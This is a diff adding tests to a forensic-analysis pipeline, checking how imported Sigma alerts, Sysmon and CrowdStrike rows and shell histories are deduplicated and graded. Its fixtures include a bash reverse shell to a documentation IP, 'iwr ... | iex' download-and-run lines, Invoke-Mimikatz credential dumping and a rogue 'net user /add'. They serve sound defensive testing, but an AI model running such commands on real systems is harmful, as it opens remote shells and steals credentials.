@@ -1861,6 +1861,202 @@ describe("pipeline import — IOC extractedFrom", () => {
     const domainIoc = state.iocs.find((i) => i.value === "evil.example.com");
     expect(domainIoc?.extractedFrom).toEqual(["so1e1"]);
   });
+
+  it("importSecurityOnion keeps one rule's alerts from two machines apart (#4186)", async () => {
+    const pipeline = new AnalysisPipeline({
+      stateStore,
+      imageLoader: async () => ({ base64: "", mimeType: "image/webp" }),
+    });
+    const alert = (host: string, src: string) => ({
+      "@timestamp": "2026-07-06T00:00:00Z",
+      "event.module": "sigma",
+      "rule.name": "Invented Remote Logon Rule",
+      "event.severity_label": "high",
+      "event_data.host.name": host,
+      "event_data.source.ip": src,
+    });
+    const rows = [alert("PC-ALFA", "203.0.113.11"), alert("PC-BRAVO", "203.0.113.12")];
+    const state = await pipeline.importSecurityOnion("c1", JSON.stringify(rows), {
+      label: "so.json",
+      idPrefix: "so1",
+      importedAt: "2026-07-06T00:00:00Z",
+    });
+
+    expect(state.forensicTimeline.map((e) => e.asset).sort()).toEqual(["PC-ALFA", "PC-BRAVO"]);
+    for (const e of state.forensicTimeline) {
+      expect(state.iocs.find((i) => i.value === e.srcIp)?.extractedFrom).toEqual([e.id]);
+    }
+  });
+
+  it("importSecurityOnion keeps two rules on one process apart beside its Sysmon row (#4188)", async () => {
+    const pipeline = new AnalysisPipeline({
+      stateStore,
+      imageLoader: async () => ({ base64: "", mimeType: "image/webp" }),
+    });
+    const image = "C:\\Tools\\invented.exe";
+    const command = "C:\\Tools\\invented.exe -run one";
+    const sha256 = "ab".repeat(32);
+    const alert = (rule: string) => ({
+      "@timestamp": "2026-07-06T00:05:00Z",
+      "event.module": "sigma",
+      "rule.name": rule,
+      "event.severity_label": "high",
+      "event_data.@timestamp": "2026-07-06T00:03:10Z",
+      "event_data.host.name": "PC-ALFA",
+      "event_data.process.executable": image,
+      "event_data.process.command_line": command,
+      "event_data.process.pid": 4321,
+      "event_data.process.hash.sha256": sha256,
+    });
+    await pipeline.importSecurityOnion(
+      "c1",
+      JSON.stringify([alert("Invented Rule One"), alert("Invented Rule Two")]),
+      { label: "so.json", idPrefix: "so1", importedAt: "2026-07-06T00:00:00Z" },
+    );
+    const sysmon = {
+      event_id: 1,
+      log_name: "Microsoft-Windows-Sysmon/Operational",
+      computer_name: "PC-ALFA",
+      "@timestamp": "2026-07-06T00:03:10Z",
+      event_data: {
+        Image: image,
+        CommandLine: command,
+        ProcessId: "4321",
+        Hashes: `SHA256=${sha256}`,
+      },
+    };
+    const state = await pipeline.importSiem("c1", JSON.stringify([sysmon]), {
+      label: "sysmon.json",
+      idPrefix: "sy1",
+      importedAt: "2026-07-06T00:00:00Z",
+    });
+
+    const texts = state.forensicTimeline.map((e) => e.description);
+    expect(texts).toHaveLength(3);
+    expect(texts.filter((t) => t.includes("Invented Rule One"))).toHaveLength(1);
+    expect(texts.filter((t) => t.includes("Invented Rule Two"))).toHaveLength(1);
+  });
+
+  it("two Velociraptor Sigma rules on one process stay named beside its Sysmon row (#4196)", async () => {
+    const pipeline = new AnalysisPipeline({
+      stateStore,
+      imageLoader: async () => ({ base64: "", mimeType: "image/webp" }),
+    });
+    const event = {
+      Image: "C:\\Tools\\invented.exe",
+      CommandLine: "invented.exe -run one",
+      ProcessId: "4321",
+    };
+    const channel = "Microsoft-Windows-Sysmon/Operational";
+    const time = "2026-07-06T00:03:10Z";
+    const hit = (title: string) => ({
+      Rule: { Title: title, Level: "medium" },
+      System: {
+        EventID: { Value: 1 },
+        Channel: channel,
+        Computer: "PC-ALFA",
+        TimeCreated: { SystemTime: Date.parse(time) / 1000 },
+      },
+      EventData: event,
+      _Source: "Windows.Sigma.Base",
+    });
+    const sigma = JSON.stringify([hit("Invented Rule One"), hit("Invented Rule Two")]);
+    const sysmon = {
+      event_id: 1,
+      log_name: channel,
+      computer_name: "PC-ALFA",
+      "@timestamp": time,
+      event_data: event,
+    };
+    const meta = (label: string, idPrefix: string) => ({ label, idPrefix, importedAt: time });
+    await pipeline.importVelociraptor("c1", sigma, meta("sigma.json", "v1"));
+    const joined = await pipeline.importSiem("c1", JSON.stringify([sysmon]), meta("sysmon.json", "sy1"));
+    const again = await pipeline.importVelociraptor("c1", sigma, meta("sigma-2.json", "v2"));
+    for (const state of [joined, again]) {
+      expect(state.forensicTimeline).toHaveLength(1);
+      const text = state.forensicTimeline[0].description;
+      expect(text.split("Invented Rule One")).toHaveLength(2);
+      expect(text.split("Invented Rule Two")).toHaveLength(2);
+    }
+  });
+
+  it("two SO-CRATES Sigma rules stay named when a CrowdStrike row of the same grade is shown (#4249)", async () => {
+    const pipeline = new AnalysisPipeline({
+      stateStore,
+      imageLoader: async () => ({ base64: "", mimeType: "image/webp" }),
+    });
+    const time = "2026-07-06T00:03:10.000Z";
+    const command = "powershell.exe -nop -enc SQBFAFgAIAAoAE4AZQB3AA==";
+    const alert = (title: string) => ({
+      timestamp: time,
+      rule_title: title,
+      rule_id: title,
+      level: "medium",
+      severity: "medium",
+      logsource: "windows/process_creation",
+      original_log: JSON.stringify({
+        EventID: 1,
+        Channel: "Microsoft-Windows-Sysmon/Operational",
+        Computer: "PC-ALFA",
+        SystemTime: time,
+        Image: "C:\\Tools\\powershell.exe",
+        CommandLine: command,
+        ProcessId: "4321",
+      }),
+    });
+    const sigma = JSON.stringify([alert("HackTool - Invented One"), alert("HackTool - Invented Two")]);
+    const falcon = JSON.stringify({
+      "#event_simpleName": "ProcessRollup2",
+      aid: "0123456789abcdef0123456789abcdef",
+      ComputerName: "PC-ALFA",
+      ContextTimeStamp: String(Date.parse(time) / 1000),
+      ImageFileName: "C:\\Tools\\powershell.exe", // spelled as in the alert, so that the rows join
+      CommandLine: command,
+      RawProcessId: "4321",
+    });
+    const meta = (label: string, idPrefix: string) => ({ label, idPrefix, importedAt: time });
+    await pipeline.importSocrates("c1", sigma, meta("sigma.json", "s1"));
+    const joined = await pipeline.importCrowdstrike("c1", falcon, meta("falcon.json", "f1"));
+    const again = await pipeline.importSocrates("c1", sigma, meta("sigma-2.json", "s2"));
+    for (const state of [joined, again]) {
+      expect(state.forensicTimeline).toHaveLength(1);
+      const text = state.forensicTimeline[0].description;
+      expect(text).toMatch(/^CrowdStrike/);
+      expect(text.split("[also matched rule: HackTool — Invented One]")).toHaveLength(2);
+      expect(text.split("[also matched rule: HackTool — Invented Two]")).toHaveLength(2);
+    }
+  });
+
+  it("Chainsaw rows from Velociraptor with a dash in the rule name do not double on a second import (#4249)", async () => {
+    const pipeline = new AnalysisPipeline({
+      stateStore,
+      imageLoader: async () => ({ base64: "", mimeType: "image/webp" }),
+    });
+    const hit = (rule: string, pid: string) => ({
+      "Rule Group": "Sigma",
+      Detection: rule,
+      Severity: "high",
+      EventTime: "2026-07-06T00:03:10Z",
+      Computer: "PC-ALFA",
+      Channel: "Microsoft-Windows-Sysmon/Operational",
+      EventID: 1,
+      EventData: { Image: `C:\\Tools\\${pid}.exe`, CommandLine: `${pid}.exe -run`, ProcessId: pid },
+      _Source: "Windows.EventLogs.Chainsaw",
+    });
+    const rows = JSON.stringify([
+      hit("HackTool - Invented One", "4321"),
+      hit("HackTool - Invented Two", "4322"),
+    ]);
+    const meta = (idPrefix: string) => ({
+      label: "chainsaw.json",
+      idPrefix,
+      importedAt: "2026-07-06T00:00:00Z",
+    });
+    const first = await pipeline.importVelociraptor("c1", rows, meta("v1"));
+    expect(first.forensicTimeline).toHaveLength(2);
+    const second = await pipeline.importVelociraptor("c1", rows, meta("v2"));
+    expect(second.forensicTimeline).toHaveLength(2);
+  });
 });
 
 // Captures every request so a test can assert on what actually reached the model. MockProvider
@@ -1985,5 +2181,97 @@ describe("pipeline import — empty imports are recorded, not silently dropped",
       importedAt: "2026-05-28T10:00:00.000Z",
     });
     expect(state.timeline.at(-1)?.description).toMatch(/no events/i);
+  });
+});
+
+// #4220: the file name says which shell the history is from, so it must reach the grading.
+describe("pipeline shell-history import — PowerShell console history", () => {
+  const LINES = "Invoke-Mimikatz -DumpCreds\nnet user helper1 Example-Word-1 /add\niex -S mix\ngit add .\n";
+  const importAs = (label: string, idPrefix: string) =>
+    new AnalysisPipeline({
+      stateStore,
+      imageLoader: async () => ({ base64: "", mimeType: "image/webp" }),
+    }).importBashHistory("c1", LINES, { label, idPrefix, importedAt: "2026-05-28T10:00:00.000Z" });
+  const grades = (state: Awaited<ReturnType<typeof importAs>>) =>
+    Object.fromEntries(
+      state.forensicTimeline.map((e) => [e.description.replace(/^Shell command[^:]*: /, ""), e.severity]),
+    );
+
+  it.each(["0001_ConsoleHost_history.txt", "0001_jdoe_ConsoleHost_history.txt"])(
+    "grades the commands of %s like a transcript",
+    async (label) => {
+      expect(grades(await importAs(label, "b1"))).toEqual({
+        "Invoke-Mimikatz -DumpCreds": "High",
+        "net user helper1 Example-Word-1 /add": "Medium",
+        "iex -S mix": "Medium",
+        "git add .": "Info",
+      });
+    },
+  );
+
+  it("does not use that check for a bash history", async () => {
+    const got = grades(await importAs("0001_jdoe.bash_history", "b1"));
+    expect(got["iex -S mix"]).toBe("Info");
+  });
+
+  it("raises rows an earlier import stored at Info, and adds none", async () => {
+    // Same empty user, no PowerShell grade: what a version without the check stored.
+    const before = await importAs("0001_.history", "b1");
+    expect(grades(before)["Invoke-Mimikatz -DumpCreds"]).toBe("Info");
+    const after = await importAs("0002_ConsoleHost_history.txt", "b2");
+    expect(after.forensicTimeline).toHaveLength(before.forensicTimeline.length);
+    expect(grades(after)["Invoke-Mimikatz -DumpCreds"]).toBe("High");
+  });
+});
+
+// #4229: a row's text is what a second import is matched on, so each row must read differently.
+describe("pipeline Velociraptor import — typed command lines imported twice", () => {
+  const linux = (Line: string, OSPath: string) => ({ Line, OSPath, _Source: "Linux.Sys.BashHistory" });
+  const windows = (Line: string, user = "user1") => ({
+    Line,
+    OSPath: `C:\\Users\\${user}\\ConsoleHost_history.txt`,
+    _Source: "Windows.System.Powershell.PSReadline",
+  });
+  const SHELL = "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1";
+  const ROWS = [
+    linux(SHELL, "/home/user1.example/.bash_history"),
+    linux(SHELL, "/root/.bash_history"),
+    linux("bash -i >& /dev/tcp/198.51.100.77/4445 0>&1", "/root/.bash_history"),
+    windows("iwr http://203.0.113.5/a.ps1 | iex"),
+    windows("iwr http://198.51.100.77/a.ps1 | iex"),
+  ];
+
+  const importAs = async (rows: object[], idPrefix: string) => {
+    const state = await new AnalysisPipeline({
+      stateStore,
+      imageLoader: async () => ({ base64: "", mimeType: "image/webp" }),
+    }).importVelociraptor("c1", JSON.stringify(rows), {
+      label: `${idPrefix}_history.json`,
+      idPrefix,
+      importedAt: "2026-05-28T10:00:00.000Z",
+    });
+    return state.forensicTimeline.map((e) => e.description).sort();
+  };
+
+  it("adds no row the second time", async () => {
+    const before = await importAs(ROWS, "v1");
+    expect(new Set(before).size).toBe(ROWS.length);
+    expect(await importAs(ROWS, "v2")).toEqual(before);
+  });
+
+  it.each([
+    [
+      "one account's shell sessions",
+      [
+        linux(SHELL, "/Users/user1/.zsh_sessions/0A1B2C3D.history"),
+        linux(SHELL, "/Users/user1/.zsh_sessions/4E5F6A7B.history"),
+        linux(SHELL, "/Users/user1/.zsh_history"),
+      ],
+    ],
+    ["two PowerShell users", [windows("Invoke-Mimikatz"), windows("Invoke-Mimikatz", "user2")]],
+  ])("keeps the same line from the files of %s on one row", async (_name, rows) => {
+    const before = await importAs(rows, "v1");
+    expect(before).toHaveLength(1);
+    expect(await importAs(rows, "v2")).toEqual(before);
   });
 });
